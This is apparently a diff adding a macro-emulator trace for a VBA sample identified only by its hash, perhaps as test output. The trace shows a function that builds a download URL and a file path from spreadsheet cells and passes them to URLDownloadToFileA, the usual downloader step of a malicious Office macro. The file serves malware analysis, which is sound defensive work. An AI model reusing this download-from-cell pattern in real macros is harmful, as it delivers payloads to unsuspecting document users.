@@ -1,0 +1,10 @@
+VBA:344a1f99e4916f2b88f098735397a2b4bb02179022dadb7d482fa8a8eb429183/________.cls:27::Dasert , FullEvaluation    , Dasert()
+VBA:344a1f99e4916f2b88f098735397a2b4bb02179022dadb7d482fa8a8eb429183/________.cls:28::Dasert , PartialEvaluation , Sheets(...)
+VBA:344a1f99e4916f2b88f098735397a2b4bb02179022dadb7d482fa8a8eb429183/________.cls:28::Dasert , UnresolvedValue   , host-data: Sheets(...) has no configured workbook sheet; using symbolic Sheets(...)
+VBA:344a1f99e4916f2b88f098735397a2b4bb02179022dadb7d482fa8a8eb429183/________.cls:28::Dasert , PartialEvaluation , Sheets(...).Range("A35")
+VBA:344a1f99e4916f2b88f098735397a2b4bb02179022dadb7d482fa8a8eb429183/________.cls:28::Dasert , PartialEvaluation , imgsrc = "http://" & Sheets(...).Range("A35")
+VBA:344a1f99e4916f2b88f098735397a2b4bb02179022dadb7d482fa8a8eb429183/________.cls:29::Dasert , PartialEvaluation , Sheets(...)
+VBA:344a1f99e4916f2b88f098735397a2b4bb02179022dadb7d482fa8a8eb429183/________.cls:29::Dasert , PartialEvaluation , Sheets(...).Range("R2")
+VBA:344a1f99e4916f2b88f098735397a2b4bb02179022dadb7d482fa8a8eb429183/________.cls:29::Dasert , PartialEvaluation , dlpath = Sheets(...).Range("R2")
+VBA:344a1f99e4916f2b88f098735397a2b4bb02179022dadb7d482fa8a8eb429183/________.cls:30::Dasert , HostAction        , urlmon!URLDownloadToFileA(0, "http://" & Sheets(...).Range("A35"), Sheets(...).Range("R2"), 0, 0)
+warning: entry point unknown; running callgraph-inferred entrypoint: 344a1f99e4916f2b88f098735397a2b4bb02179022dadb7d482fa8a8eb429183/________.cls::Dasert
